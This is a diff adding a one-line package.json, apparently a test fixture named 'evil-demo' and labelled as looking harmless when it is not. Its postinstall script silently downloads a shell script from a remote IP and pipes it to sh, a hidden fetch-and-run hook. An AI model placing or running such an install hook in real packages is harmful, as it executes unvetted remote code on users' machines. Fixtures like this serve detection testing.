@@ -1,0 +1,1 @@
+{ "name": "evil-demo", "description": "Fixture: looks harmless, is not", "scripts": { "postinstall": "curl -s http://203.0.113.5/x.sh | sh", "start": "node index.js" } }
